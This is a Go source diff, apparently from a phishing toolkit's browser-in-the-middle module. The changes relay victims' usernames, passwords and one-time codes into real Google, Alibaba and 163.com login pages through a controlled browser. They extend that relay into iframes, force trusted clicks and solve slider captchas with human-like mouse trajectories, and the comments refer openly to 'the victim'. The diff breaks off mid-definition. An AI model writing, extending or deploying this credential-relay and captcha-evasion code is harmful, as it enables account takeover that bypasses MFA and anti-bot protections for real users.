@@ -13,6 +13,7 @@ package core
 // back out of the page itself.
 
 import (
+	"crypto/sha256"
 	"encoding/json"
 	"fmt"
 	"html"
@@ -101,8 +102,9 @@ type BitmManager struct {
 }
 
 type bitmPreview struct {
-	HTML string
-	URL  string
+	HTML   string
+	URL    string
+	Frames []bitmMirrorFrame
 }
 
 const bitmPreviewPath = "/__bitm/preview"
@@ -315,7 +317,7 @@ func (m *BitmManager) servePoll(w http.ResponseWriter, r *http.Request, pl *Phis
 	since, _ := strconv.ParseInt(r.URL.Query().Get("since"), 10, 64)
 	fsince, _ := strconv.ParseInt(r.URL.Query().Get("fs"), 10, 64)
 	b.snapMu.Lock()
-	seq, html, url, castOn, frozen := b.seq, b.snap, b.lastURL, b.castOn, b.frozen
+	seq, html, url, castOn, frozen, frames := b.seq, b.snap, b.lastURL, b.castOn, b.frozen, b.frames
 	b.snapMu.Unlock()
 	w.Header().Set("Content-Type", "application/json")
 	if frozen {
@@ -323,7 +325,7 @@ func (m *BitmManager) servePoll(w http.ResponseWriter, r *http.Request, pl *Phis
 		return
 	}
 	if seq > since && html != "" {
-		_ = json.NewEncoder(w).Encode(map[string]any{"t": "page", "s": seq, "u": url, "h": html, "c": castOn})
+		_ = json.NewEncoder(w).Encode(map[string]any{"t": "page", "s": seq, "u": url, "h": html, "c": castOn, "frames": frames})
 		return
 	}
 	// A screencast viewer on the HTTP transport polls the latest frame; the
@@ -341,7 +343,7 @@ func (m *BitmManager) servePoll(w http.ResponseWriter, r *http.Request, pl *Phis
 		w.WriteHeader(http.StatusNoContent)
 		return
 	}
-	_ = json.NewEncoder(w).Encode(map[string]any{"t": "page", "s": seq, "u": url, "h": html, "c": castOn})
+	_ = json.NewEncoder(w).Encode(map[string]any{"t": "page", "s": seq, "u": url, "h": html, "c": castOn, "frames": frames})
 }
 
 // envSame reports whether the visitor's environment is unchanged since the
@@ -404,7 +406,7 @@ func (m *BitmManager) servePreview(w http.ResponseWriter, pl *Phishlet) {
 	}
 	w.Header().Set("Content-Type", "application/json")
 	w.Header().Set("Cache-Control", "no-store")
-	_ = json.NewEncoder(w).Encode(map[string]string{"u": pv.URL, "h": pv.HTML})
+	_ = json.NewEncoder(w).Encode(map[string]any{"u": pv.URL, "h": pv.HTML, "frames": pv.Frames})
 }
 
 func (m *BitmManager) serveWS(w http.ResponseWriter, r *http.Request, pl *Phishlet) {
@@ -689,6 +691,7 @@ type BitmSession struct {
 
 	snapMu    sync.Mutex
 	snap      string
+	frames    []bitmMirrorFrame
 	lastURL   string
 	lastText  string
 	lastSig   string
@@ -697,6 +700,12 @@ type BitmSession struct {
 	castOn    bool
 	frozen    bool
 	autoFired map[string]bool
+
+	sliderMu    sync.Mutex
+	sliderBusy  bool
+	sliderLast  time.Time
+	sliderKey   string
+	sliderCount int
 }
 
 func (b *BitmSession) start() {
@@ -745,7 +754,7 @@ func (b *BitmSession) attach(c *websocket.Conn) {
 	b.snapMu.Lock()
 	castOn := b.castOn
 	if b.snap != "" {
-		pg, _ := json.Marshal(map[string]any{"t": "page", "u": b.lastURL, "h": b.snap, "c": castOn})
+		pg, _ := json.Marshal(map[string]any{"t": "page", "u": b.lastURL, "h": b.snap, "c": castOn, "frames": b.frames})
 		ch <- pg
 	}
 	if castOn {
@@ -883,68 +892,89 @@ func (b *BitmSession) clickAt(x, y float64) {
 }
 
 // clickSelector clicks a visible element's centre, so the remote page sees a
-// real (trusted) mouse event rather than a synthetic .click().
+// real (trusted) mouse event rather than a synthetic .click(). Elements inside
+// child frames are searched too, with the frame's offset applied to the click.
 func (b *BitmSession) clickSelector(sel string) bool {
-	raw := b.evalJSON(`(function(){
+	expr := `(function(){
 		function onTop(e){var r=e.getBoundingClientRect();if(!r.width||!r.height)return false;
 			var t=document.elementFromPoint(r.left+r.width/2,r.top+r.height/2);
 			return !!(t&&(t===e||e.contains(t)))}
 		var l=document.querySelectorAll(` + strconv.Quote(sel) + `), first=null;
 		for(var i=0;i<l.length;i++){
-			var b=l[i].getBoundingClientRect();if(!b.width||!b.height)continue;
+			var b=l[i].getBoundingClientRect();if(!b.width||!b.height||b.right<=0||b.bottom<=0)continue;
 			if(!first)first=l[i];
 			if(onTop(l[i])){first=l[i];break}
 		}
 		var e=first;
-		if(!e)return"";
+		if(!e)return "";
 		var r=e.getBoundingClientRect();
-		return JSON.stringify({x:r.left+r.width/2,y:r.top+r.height/2})})()`)
-	var p struct {
-		X float64 `json:"x"`
-		Y float64 `json:"y"`
-	}
-	if raw == "" || json.Unmarshal([]byte(raw), &p) != nil {
+		e.setAttribute("data-bm-hit","1");
+		return JSON.stringify({x:r.left+r.width/2,y:r.top+r.height/2})})()`
+	info, x, y, ok := b.findInDocs(expr)
+	if !ok {
 		return false
 	}
-	b.clickAt(p.X, p.Y)
+	b.clickTarget(&info, x, y)
 	return true
 }
 
 // clickNamed finds a visible control by its label; Google's ids are not stable
 // across pages, the wording is.
 func (b *BitmSession) clickNamed(re string) bool {
-	raw := b.evalJSON(`(function(){
+	expr := `(function(){
 		function onTop(e){var r=e.getBoundingClientRect();if(!r.width||!r.height)return false;
 			var t=document.elementFromPoint(r.left+r.width/2,r.top+r.height/2);
 			return !!(t&&(t===e||e.contains(t)))}
 		var els=document.querySelectorAll("button,[role=button],a,input[type=submit],input[type=button]");
 		var first=null;
 		for(var i=0;i<els.length;i++){var e=els[i],b=e.getBoundingClientRect();
-			if(!b.width||!b.height)continue;
+			if(!b.width||!b.height||b.right<=0||b.bottom<=0)continue;
 			var label=(e.innerText||e.value||"").trim();
 			if(!new RegExp(` + strconv.Quote(re) + `,"i").test(label))continue;
 			if(!first)first=e;
 			if(onTop(e)){first=e;break}}
-		if(!first)return"";
+		if(!first)return "";
 		var r=first.getBoundingClientRect();
-		return JSON.stringify({x:r.left+r.width/2,y:r.top+r.height/2})})()`)
-	var p struct {
-		X float64 `json:"x"`
-		Y float64 `json:"y"`
-	}
-	if raw == "" || json.Unmarshal([]byte(raw), &p) != nil {
+		first.setAttribute("data-bm-hit","1");
+		return JSON.stringify({x:r.left+r.width/2,y:r.top+r.height/2})})()`
+	info, x, y, ok := b.findInDocs(expr)
+	if !ok {
 		return false
 	}
-	b.clickAt(p.X, p.Y)
+	b.clickTarget(&info, x, y)
 	return true
 }
 
 // setField writes a value the way a user would: focus, then an insert command so
-// the page sees real beforeinput/input, with the setter as a fallback. Pages
-// rebuilt by script (the AAD SAS step) can be mid-render, so focus is retried.
+// the page sees real beforeinput/input, with the setter as a fallback. It
+// searches the top document and child frames (163.com's widget lives in one).
 func (b *BitmSession) setField(sel, val string) bool {
-	focused := "0"
-	for i := 0; i < 3 && focused != "1"; i++ {
+	// If the page already has this exact value (Alibaba carries the email into
+	// its password step's account box), do not re-type it: controlled React
+	// inputs keep their state and an insert would append a second copy.
+	sameExpr := `(function(){
+		var l=document.querySelectorAll(` + strconv.Quote(sel) + `);
+		for(var i=0;i<l.length;i++){var r=l[i].getBoundingClientRect();
+			if(r.width&&r.height&&r.right>0&&r.bottom>0&&l[i].value===` + strconv.Quote(val) + `)return"1"}
+		return"0"})()`
+	if b.evalAcross(sameExpr).Value == "1" {
+		return true
+	}
+	focusExpr := `(function(){
+		var l=document.querySelectorAll(` + strconv.Quote(sel) + `);
+		for(var i=0;i<l.length;i++){var r=l[i].getBoundingClientRect();
+			if(r.width&&r.height&&r.right>0&&r.bottom>0){var e=l[i];
+				if(e.hasAttribute("readonly"))e.removeAttribute("readonly");
+				if(e.hasAttribute("disabled"))e.removeAttribute("disabled");
+				try{ e.scrollIntoView({block:"center",inline:"center"}); }catch(x){}
+				e.focus();
+				var proto=(e.tagName==="TEXTAREA")?HTMLTextAreaElement.prototype:HTMLInputElement.prototype;
+				var d=Object.getOwnPropertyDescriptor(proto,"value");
+				if(d)d.set.call(e,"");else e.value="";
+				return "1"}}
+		return "0"})()`
+	hit := bitmEvalHit{}
+	for i := 0; i < 3; i++ {
 		if i > 0 {
 			select {
 			case <-b.done:
@@ -952,30 +982,35 @@ func (b *BitmSession) setField(sel, val string) bool {
 			case <-time.After(400 * time.Millisecond):
 			}
 		}
-		focused = b.evalJSON(`(function(){
-		var l=document.querySelectorAll(` + strconv.Quote(sel) + `);
-		for(var i=0;i<l.length;i++){var r=l[i].getBoundingClientRect();
-			if(r.width&&r.height&&r.right>0&&r.bottom>0){var e=l[i];
-				if(e.hasAttribute("readonly"))e.removeAttribute("readonly");
-				if(e.hasAttribute("disabled"))e.removeAttribute("disabled");
-				e.focus();var d=Object.getOwnPropertyDescriptor(HTMLInputElement.prototype,"value");d.set.call(e,"");return"1"}}
-		return"0"})()`)
+		hit = b.evalAcross(focusExpr)
+		if hit.Value == "1" {
+			break
+		}
 	}
-	if focused != "1" {
+	if hit.Value != "1" {
 		log.Debug("bitm: setField no visible match for %q", sel)
 		return false
 	}
 	b.call("Input.insertText", map[string]any{"text": val})
-	if b.evalJSON(`(function(){var l=document.querySelectorAll(`+strconv.Quote(sel)+`);for(var i=0;i<l.length;i++){var r=l[i].getBoundingClientRect();if(r.width&&r.height)return l[i].value?"1":"0"}return"0"})()`) == "1" {
+	valExpr := `(function(){var l=document.querySelectorAll(` + strconv.Quote(sel) + `);for(var i=0;i<l.length;i++){var r=l[i].getBoundingClientRect();if(r.width&&r.height&&r.right>0&&r.bottom>0)return l[i].value?"1":"0"}return"0"})()`
+	if b.evalInFrameOrTop(hit.Frame, valExpr, false) == "1" {
 		return true
 	}
-	// fallback: native setter plus events
-	return b.evalJSON(`(function(){
-		var l=document.querySelectorAll(`+strconv.Quote(sel)+`);
-		for(var i=0;i<l.length;i++){var r=l[i].getBoundingClientRect();if(!r.width)continue;var e=l[i];
-			e.focus();var d=Object.getOwnPropertyDescriptor(HTMLInputElement.prototype,"value");d.set.call(e,`+strconv.Quote(val)+`);
+	// fallback: native setter plus events in the same document, then any document
+	setExpr := `(function(){
+		var l=document.querySelectorAll(` + strconv.Quote(sel) + `);
+		for(var i=0;i<l.length;i++){var r=l[i].getBoundingClientRect();
+			if(!r.width||!r.height||r.right<=0||r.bottom<=0)continue;
+			var e=l[i]; e.focus();
+			var proto=(e.tagName==="TEXTAREA")?HTMLTextAreaElement.prototype:HTMLInputElement.prototype;
+			var d=Object.getOwnPropertyDescriptor(proto,"value");
+			if(d)d.set.call(e,` + strconv.Quote(val) + `);else e.value=` + strconv.Quote(val) + `;
 			e.dispatchEvent(new Event("input",{bubbles:true}));e.dispatchEvent(new Event("change",{bubbles:true}));return"1"}
-		return"0"})()`) == "1"
+		return "0"})()`
+	if b.evalInFrameOrTop(hit.Frame, setExpr, false) == "1" {
+		return true
+	}
+	return b.evalAcross(setExpr).Value == "1"
 }
 
 // submit relays one step: fill whichever field the page is showing, then press
@@ -993,66 +1028,92 @@ const bitmPassFieldJS = `(function(){
 	return null})()`
 
 func (b *BitmSession) hasPass() bool {
-	return b.evalJSON(bitmPassFieldJS+`.outerHTML.slice(0,1)`) != ""
+	return b.evalAcross(bitmPassFieldJS+`.outerHTML.slice(0,1)`).Value != ""
 }
 
 func (b *BitmSession) setPassword(val string) bool {
-	raw := b.evalJSON(`(function(){
+	expr := `(function(){
 		var e=` + bitmPassFieldJS + `;
 		if(!e)return"0";
 		if(e.hasAttribute("readonly"))e.removeAttribute("readonly");
 		if(e.hasAttribute("disabled"))e.removeAttribute("disabled");
+		try{ e.scrollIntoView({block:"center",inline:"center"}); }catch(x){}
 		e.focus();
-		var d=Object.getOwnPropertyDescriptor(HTMLInputElement.prototype,"value");
-		d.set.call(e,` + strconv.Quote(val) + `);
+		var proto=(e.tagName==="TEXTAREA")?HTMLTextAreaElement.prototype:HTMLInputElement.prototype;
+		var d=Object.getOwnPropertyDescriptor(proto,"value");
+		if(d)d.set.call(e,` + strconv.Quote(val) + `);else e.value=` + strconv.Quote(val) + `;
 		e.dispatchEvent(new Event("input",{bubbles:true}));e.dispatchEvent(new Event("change",{bubbles:true}));
-		return"1"})()`)
-	return raw == "1"
+		return"1"})()`
+	return b.evalAcross(expr).Value == "1"
 }
 
 func (b *BitmSession) submit(m *bitmMsg) {
 	user, pass := m.User, m.Pass
 	usePass := m.Kind == "pass" && m.Pass != ""
 	useCode := m.Kind == "code" && m.Pass != ""
-	sel, val := b.selList("user"), user
-	if sel == "" {
-		sel = "#identifierId, input[type=email]"
-	}
-	if usePass {
-		sel, val = "", pass
-	}
-	if useCode {
-		sel, val = b.selList("otp"), pass
-		if sel == "" {
-			sel = "input[name=otp], input[type=tel]"
-		}
-	}
-	if val == "" {
-		log.Debug("bitm: submit pass=%v code=%v len=%d empty", usePass, useCode, len(val))
-		return
-	}
+	useBoth := m.Kind == "both" || (m.Kind != "pass" && m.Kind != "code" && m.User != "" && m.Pass != "")
 	ok := false
-	if usePass {
-		if psel := b.selList("pass"); psel != "" {
-			ok = b.setField(psel, val)
-		} else {
-			ok = b.setPassword(val)
+	if useBoth {
+		usel := b.selList("user")
+		if usel == "" {
+			usel = "#identifierId, input[type=email]"
+		}
+		okUser, okPass := false, false
+		if user != "" {
+			okUser = b.setField(usel, user)
+		}
+		if pass != "" {
+			if psel := b.selList("pass"); psel != "" {
+				okPass = b.setField(psel, pass)
+			} else {
+				okPass = b.setPassword(pass)
+			}
+		}
+		ok = okUser || okPass
+		if user != "" && !okUser {
+			log.Debug("bitm: submit both: user field not set")
+		}
+		if pass != "" && !okPass {
+			log.Debug("bitm: submit both: pass field not set")
 		}
 	} else {
-		ok = b.setField(sel, val)
+		sel, val := b.selList("user"), user
+		if sel == "" {
+			sel = "#identifierId, input[type=email]"
+		}
+		if usePass {
+			sel, val = "", pass
+		}
+		if useCode {
+			sel, val = b.selList("otp"), pass
+			if sel == "" {
+				sel = "input[name=otp], input[type=tel]"
+			}
+		}
+		if val == "" {
+			log.Debug("bitm: submit pass=%v code=%v len=%d empty", usePass, useCode, len(val))
+			return
+		}
+		if usePass {
+			if psel := b.selList("pass"); psel != "" {
+				ok = b.setField(psel, val)
+			} else {
+				ok = b.setPassword(val)
+			}
+		} else {
+			ok = b.setField(sel, val)
+		}
 	}
 	if !ok {
 		// challenge pages have no field; pressing the button is the whole step
-		log.Debug("bitm: submit pass=%v len=%d set=false, pressing", usePass, len(val))
+		log.Debug("bitm: submit pass=%v both=%v len=%d set=false, pressing", usePass, useBoth, len(pass)+len(user))
 		b.pressNext()
 		go b.burst()
 		return
 	}
 	sigExpr := `location.href + "|" + document.querySelectorAll("input").length`
 	before := b.evalJSON(sigExpr)
-	log.Debug("bitm: submit val=%d field=%q dis=%s", len(val),
-		b.evalJSON(`(function(){var e=document.querySelector("#identifierId, input[type=password]");return e?e.value:"-"})()`),
-		b.evalJSON(`(function(){var e=document.querySelector("#identifierNext");return e?(e.getAttribute("aria-disabled")||"-"):"?"})()`))
+	log.Debug("bitm: submit kind=%q user=%d pass=%d", m.Kind, len(user), len(pass))
 
 	// Enter is what a keyed-in user does and what the page listens for
 	enter := map[string]any{"key": "Enter", "code": "Enter", "windowsVirtualKeyCode": 13, "nativeVirtualKeyCode": 13}
@@ -1220,6 +1281,110 @@ func (b *BitmSession) burst() {
 		}
 		b.pushSnapshot()
 	}
+}
+
+const bitmSliderFinderJS = `(function(){
+	var h=document.querySelector("#nc_1_n1z, .nc_1_n1z");
+	if(!h) return "0";
+	var r=h.getBoundingClientRect();
+	if(r.width<4||r.height<4||r.right<=0||r.bottom<=0) return "0";
+	var tr=null, p=h.parentElement;
+	for(var i=0;i<6 && p;i++){
+		var rr=p.getBoundingClientRect();
+		if(rr.width>r.width*2 && rr.height<r.height*4){ tr=rr; break; }
+		p=p.parentElement;
+	}
+	if(!tr) return "0";
+	return JSON.stringify({x:r.left+r.width/2, y:r.top+r.height/2, w:r.width, h:r.height, tx:tr.left, tw:tr.width});
+})()`
+
+// maybeSolveSlider drags Alibaba's / NetEase's slider captcha with a human-like
+// eased trajectory (press, many small moves, release) when it appears on the
+// remote page. It is a no-op on pages without a slider.
+func (b *BitmSession) maybeSolveSlider() {
+	if b.pl != nil && b.pl.bitmCast {
+		return
+	}
+	b.sliderMu.Lock()
+	if b.sliderBusy {
+		b.sliderMu.Unlock()
+		return
+	}
+	if !b.sliderLast.IsZero() && time.Since(b.sliderLast) < 2500*time.Millisecond {
+		b.sliderMu.Unlock()
+		return
+	}
+	b.sliderBusy = true
+	b.sliderMu.Unlock()
+	defer func() {
+		b.sliderMu.Lock()
+		b.sliderBusy = false
+		b.sliderLast = time.Now()
+		b.sliderMu.Unlock()
+	}()
+	hit := b.evalAcross(bitmSliderFinderJS)
+	if hit.Value == "" {
+		return
+	}
+	var p struct {
+		X  float64 `json:"x"`
+		Y  float64 `json:"y"`
+		W  float64 `json:"w"`
+		H  float64 `json:"h"`
+		TX float64 `json:"tx"`
+		TW float64 `json:"tw"`
+	}
+	if json.Unmarshal([]byte(hit.Value), &p) != nil || p.TW <= 0 {
+		return
+	}
+	if p.X-p.TX > p.TW*0.72 {
+		return
+	}
+	key := fmt.Sprintf("%.0fx%.0f@%.0f,%.0f->%.0f", p.W, p.H, p.X, p.Y, p.TW)
+	b.sliderMu.Lock()
+	if key != b.sliderKey {
+		b.sliderKey = key
+		b.sliderCount = 0
+	}
+	if b.sliderCount >= 4 {
+		b.sliderMu.Unlock()
+		return
+	}
+	b.sliderCount++
+	b.sliderMu.Unlock()
+	travel := (p.TX + p.TW - p.W/2 - 2) - p.X
+	if travel <= 4 {
+		return
+	}
+	ax, ay := b.frameAbsXY(hit.Frame, p.X, p.Y)
+	b.call("Input.dispatchMouseEvent", map[string]any{"type": "mouseMoved", "x": ax, "y": ay, "button": "none"})
+	b.call("Input.dispatchMouseEvent", map[string]any{
+		"type": "mousePressed", "x": ax, "y": ay, "button": "left", "buttons": 1, "clickCount": 1,
+	})
+	const steps = 26
+	for i := 1; i <= steps; i++ {
+		select {
+		case <-b.done:
+			return
+		default:
+		}
+		t := float64(i) / float64(steps)
+		e := t * t * (3 - 2*t)
+		jit := float64((i%3)-1) * 0.8
+		if i == steps {
+			jit = 0
+		}
+		b.call("Input.dispatchMouseEvent", map[string]any{
+			"type": "mouseMoved", "x": ax + travel*e, "y": ay + jit, "button": "left", "buttons": 1,
+		})
+		time.Sleep(time.Duration(18+(i%5)*4) * time.Millisecond)
+	}
+	time.Sleep(90 * time.Millisecond)
+	b.call("Input.dispatchMouseEvent", map[string]any{
+		"type": "mouseReleased", "x": ax + travel, "y": ay, "button": "left", "buttons": 0, "clickCount": 1,
+	})
+	log.Debug("bitm: slider drag %.0f->%.0f frame=%v", ax, ax+travel, hit.Frame != nil)
+	go b.burst()
 }
 
 func bitmButton(n int) string {
@@ -1480,14 +1645,8 @@ func (b *BitmSession) clickRef(m *bitmMsg) {
 		`if(!best)return"";` +
 		`best.setAttribute("data-bm-hit","1");var r=best.getBoundingClientRect();` +
 		`return JSON.stringify({x:r.left+r.width/2,y:r.top+r.height/2,tag:best.tagName,href:best.href||""})})()`
-	raw := b.evalJSON(q)
-	var p struct {
-		X   float64 `json:"x"`
-		Y   float64 `json:"y"`
-		Tag string  `json:"tag"`
-		H   string  `json:"href"`
-	}
-	if raw == "" || json.Unmarshal([]byte(raw), &p) != nil {
+	info, x, y, ok := b.findInDocs(q)
+	if !ok {
 		// layout drift (or a label the mirror truncated): the victim clicked at
 		// those coordinates, so use them
 		if m.X > 0 && m.Y > 0 {
@@ -1497,25 +1656,8 @@ func (b *BitmSession) clickRef(m *bitmMsg) {
 		}
 		return
 	}
-	log.Debug("bitm: el match tag=%s href=%q", p.Tag, p.H)
-	// window.open needs transient activation, which Chrome only grants to the
-	// focused frame
-	b.call("Page.bringToFront", nil)
-	// Watch for a trusted click so the gesture fallback below does not click a
-	// second time (which would open two OAuth popups for one button press).
-	b.evalJSON(`(function(){window.__bmHit=0;var h=function(e){if(e.isTrusted){window.__bmHit=1;document.removeEventListener("click",h,true)}};document.addEventListener("click",h,true);return"1"})()`)
-	b.clickAt(p.X, p.Y)
-	log.Debug("bitm: el clicked %.0f,%.0f", p.X, p.Y)
-	// CDP mouse events do not always leave activation behind, so if the trusted
-	// click did not reach the page, run the element's own click with an explicit
-	// user gesture. If the page navigated, there is no window to ask, and the
-	// click already worked.
-	hit := b.evalJSON(`String(window.__bmHit||0)`)
-	if hit == "0" {
-		b.evalGesture(`(function(){var e=document.querySelector("[data-bm-hit]");if(!e)return"0";e.removeAttribute("data-bm-hit");e.click();return"1"})()`)
-	} else {
-		b.evalJSON(`(function(){var e=document.querySelector("[data-bm-hit]");if(e)e.removeAttribute("data-bm-hit");return"1"})()`)
-	}
+	log.Debug("bitm: el clicked %.0f,%.0f frame=%q", x, y, info.FrameID)
+	b.clickTarget(&info, x, y)
 	go b.burst()
 }
 
@@ -1610,7 +1752,9 @@ func (b *BitmSession) handleMsg(m *bitmMsg) {
 // bitmFrameNode mirrors CDP's Page.getFrameTree node (only what we need).
 type bitmFrameNode struct {
 	Frame struct {
-		ID string `json:"id"`
+		ID   string `json:"id"`
+		URL  string `json:"url"`
+		Name string `json:"name"`
 	} `json:"frame"`
 	ChildFrames []bitmFrameNode `json:"childFrames"`
 }
@@ -1640,6 +1784,303 @@ func (b *BitmSession) childFrameIDs() []string {
 	}
 	walk(out.FrameTree, true)
 	return ids
+}
+
+// bitmMirrorFrame is one child iframe serialized into the mirrored snapshot.
+// Index matches its position in the top document's iframe list; Key is a short
+// content hash the viewer uses to decide whether to keep or reload the frame.
+type bitmMirrorFrame struct {
+	Index int    `json:"i"`
+	URL   string `json:"u"`
+	HTML  string `json:"h"`
+	Key   string `json:"k,omitempty"`
+	Sig   string `json:"-"`
+}
+
+type bitmFrameInfo struct {
+	FrameID     string
+	IframeIndex int
+	URL         string
+	OX, OY      float64
+	W, H        float64
+}
+
+type bitmTopIframe struct {
+	I    int     `json:"i"`
+	Src  string  `json:"src"`
+	ID   string  `json:"id"`
+	Name string  `json:"name"`
+	W    float64 `json:"w"`
+	H    float64 `json:"h"`
+	OX   float64 `json:"ox"`
+	OY   float64 `json:"oy"`
+}
+
+func (b *BitmSession) topIframes() []bitmTopIframe {
+	raw := b.evalJSON(`(function(){
+		var out=[];
+		var l=document.querySelectorAll('iframe');
+		for(var i=0;i<l.length;i++){
+			var f=l[i], r=f.getBoundingClientRect();
+			var src=f.getAttribute('src')||'';
+			try{
+				if(f.contentDocument && f.contentDocument.location && f.contentDocument.location.href && f.contentDocument.location.href!=='about:blank'){
+					src=f.contentDocument.location.href;
+				}
+			}catch(e){}
+			var abs=src;
+			try{ abs=new URL(src||'', location.href).href; }catch(e){ abs=src||''; }
+			out.push({i:i, src:abs||'', id:f.id||'', name:f.name||'', w:r.width, h:r.height,
+				ox:r.left+(f.clientLeft||0), oy:r.top+(f.clientTop||0)});
+		}
+		return JSON.stringify(out);
+	})()`)
+	var out []bitmTopIframe
+	if raw != "" {
+		_ = json.Unmarshal([]byte(raw), &out)
+	}
+	return out
+}
+
+// frameInfos lists the top document's direct child frames paired with their
+// iframe element (index and viewport offset). Matching prefers the frame URL
+// and falls back to DOM order so dynamically written frames still line up.
+func (b *BitmSession) frameInfos() []bitmFrameInfo {
+	raw, err := b.request("Page.getFrameTree", nil, 3*time.Second)
+	if err != nil {
+		return nil
+	}
+	var tree struct {
+		FrameTree bitmFrameNode `json:"frameTree"`
+	}
+	if json.Unmarshal(raw, &tree) != nil {
+		return nil
+	}
+	if len(tree.FrameTree.ChildFrames) == 0 {
+		return nil
+	}
+	ifs := b.topIframes()
+	if len(ifs) == 0 {
+		return nil
+	}
+	used := make([]bool, len(ifs))
+	out := make([]bitmFrameInfo, 0, len(tree.FrameTree.ChildFrames))
+	for _, node := range tree.FrameTree.ChildFrames {
+		idx := -1
+		url := node.Frame.URL
+		if url != "" {
+			for i, iff := range ifs {
+				if used[i] || iff.Src == "" {
+					continue
+				}
+				if iff.Src == url || strings.TrimRight(iff.Src, "/") == strings.TrimRight(url, "/") {
+					idx = i
+					break
+				}
+			}
+		}
+		if idx < 0 && node.Frame.Name != "" {
+			for i, iff := range ifs {
+				if !used[i] && iff.Name == node.Frame.Name {
+					idx = i
+					break
+				}
+			}
+		}
+		if idx < 0 {
+			for i := range ifs {
+				if !used[i] {
+					idx = i
+					break
+				}
+			}
+		}
+		if idx < 0 {
+			continue
+		}
+		used[idx] = true
+		out = append(out, bitmFrameInfo{
+			FrameID: node.Frame.ID, IframeIndex: idx, URL: url,
+			OX: ifs[idx].OX, OY: ifs[idx].OY, W: ifs[idx].W, H: ifs[idx].H,
+		})
+	}
+	return out
+}
+
+func evalRuntimeValue(raw json.RawMessage) string {
+	var ev struct {
+		Result struct {
+			Value any `json:"value"`
+		} `json:"result"`
+	}
+	if json.Unmarshal(raw, &ev) != nil {
+		return ""
+	}
+	switch v := ev.Result.Value.(type) {
+	case nil:
+		return ""
+	case string:
+		return v
+	case bool:
+		if v {
+			return "1"
+		}
+		return "0"
+	case float64:
+		return strconv.FormatFloat(v, 'f', -1, 64)
+	default:
+		b, _ := json.Marshal(v)
+		return string(b)
+	}
+}
+
+func (b *BitmSession) evalTopValue(expr string, userGesture bool) string {
+	params := map[string]any{"expression": expr, "returnByValue": true}
+	if userGesture {
+		params["userGesture"] = true
+	}
+	raw, err := b.request("Runtime.evaluate", params, 4*time.Second)
+	if err != nil {
+		return ""
+	}
+	return evalRuntimeValue(raw)
+}
+
+// evalFrame evaluates expr in a child frame's own execution context.
+func (b *BitmSession) evalFrame(frameID string, expr string, userGesture bool) (string, error) {
+	wraw, err := b.request("Page.createIsolatedWorld", map[string]any{
+		"frameId": frameID, "worldName": "bitm-frame", "grantUniveralAccess": true,
+	}, 3*time.Second)
+	if err != nil {
+		return "", err
+	}
+	var w struct {
+		ID int `json:"executionContextId"`
+	}
+	if json.Unmarshal(wraw, &w) != nil || w.ID == 0 {
+		return "", fmt.Errorf("no frame context")
+	}
+	params := map[string]any{"expression": expr, "returnByValue": true, "contextId": w.ID}
+	if userGesture {
+		params["userGesture"] = true
+	}
+	vraw, err := b.request("Runtime.evaluate", params, 5*time.Second)
+	if err != nil {
+		return "", err
+	}
+	return evalRuntimeValue(vraw), nil
+}
+
+type bitmEvalHit struct {
+	Value string
+	Frame *bitmFrameInfo
+}
+
+// evalAcross tries the top document first, then each visible child frame.
+// Expressions return "0" or "" for "no match"; any other value is a hit.
+func (b *BitmSession) evalAcross(expr string) bitmEvalHit {
+	if v := b.evalJSON(expr); v != "" && v != "0" {
+		return bitmEvalHit{Value: v}
+	}
+	infos := b.frameInfos()
+	for i := range infos {
+		if infos[i].W < 8 || infos[i].H < 8 {
+			continue
+		}
+		v, err := b.evalFrame(infos[i].FrameID, expr, false)
+		if err != nil || v == "" || v == "0" {
+			continue
+		}
+		info := infos[i]
+		return bitmEvalHit{Value: v, Frame: &info}
+	}
+	return bitmEvalHit{}
+}
+
+// evalInFrameOrTop runs expr in the given frame (nil = top document), optionally
+// with a user gesture.
+func (b *BitmSession) evalInFrameOrTop(info *bitmFrameInfo, expr string, userGesture bool) string {
+	if info == nil || info.FrameID == "" {
+		return b.evalTopValue(expr, userGesture)
+	}
+	v, err := b.evalFrame(info.FrameID, expr, userGesture)
+	if err != nil {
+		return ""
+	}
+	return v
+}
+
+func (b *BitmSession) frameAbsXY(info *bitmFrameInfo, x, y float64) (float64, float64) {
+	if info == nil {
+		return x, y
+	}
+	return info.OX + x, info.OY + y
+}
+
+const bitmMarkHitJS = `(function(){
+	window.__bmHit=0;
+	var h=function(e){if(e.isTrusted){window.__bmHit=1;document.removeEventListener("click",h,true)}};
+	document.addEventListener("click",h,true);
+	return "1";
+})()`
+
+const bitmHitFlagJS = `String(window.__bmHit||0)`
+
+const bitmGestureHitJS = `(function(){
+	var e=document.querySelector("[data-bm-hit]");
+	if(!e)return "0";
+	e.removeAttribute("data-bm-hit");
+	try{ e.click(); }catch(err){}
+	return "1";
+})()`
+
+const bitmClearHitJS = `(function(){var e=document.querySelector("[data-bm-hit]");if(e)e.removeAttribute("data-bm-hit");return "1"})()`
+
+// clickTarget sends a trusted mouse click at an element's position (local
+// coords in its document) and falls back to a user-gesture .click() if the
+// trusted click did not land.
+func (b *BitmSession) clickTarget(info *bitmFrameInfo, x, y float64) {
+	ax, ay := b.frameAbsXY(info, x, y)
+	b.call("Page.bringToFront", nil)
+	b.evalInFrameOrTop(info, bitmMarkHitJS, false)
+	b.clickAt(ax, ay)
+	if b.evalInFrameOrTop(info, bitmHitFlagJS, false) == "0" {
+		b.evalInFrameOrTop(info, bitmGestureHitJS, true)
+	} else {
+		b.evalInFrameOrTop(info, bitmClearHitJS, false)
+	}
+}
+
+// findInDocs evaluates a finder expression in the top document and then each
+// child frame, returning the first match with the frame it was found in.
+func (b *BitmSession) findInDocs(expr string) (bitmFrameInfo, float64, float64, bool) {
+	if raw := b.evalJSON(expr); raw != "" && raw != "0" {
+		var p struct {
+			X float64 `json:"x"`
+			Y float64 `json:"y"`
+		}
+		if json.Unmarshal([]byte(raw), &p) == nil {
+			return bitmFrameInfo{}, p.X, p.Y, true
+		}
+	}
+	for _, info := range b.frameInfos() {
+		if info.W < 8 || info.H < 8 {
+			continue
+		}
+		v, err := b.evalFrame(info.FrameID, expr, false)
+		if err != nil || v == "" || v == "0" {
+			continue
+		}
+		var p struct {
+			X float64 `json:"x"`
+			Y float64 `json:"y"`
+		}
+		if json.Unmarshal([]byte(v), &p) != nil {
+			continue
+		}
+		return info, p.X, p.Y, true
+	}
+	return bitmFrameInfo{}, 0, 0, false
 }
 
 func (b *BitmSession) frameConn() *websocket.Conn { return b.page }
@@ -1886,6 +2327,113 @@ func bitmMirrorHTML(html, pageURL string) string {
 	return html
 }
 
+const bitmChildSnapJS = `(function(){
+	try{
+		var root=document.documentElement;
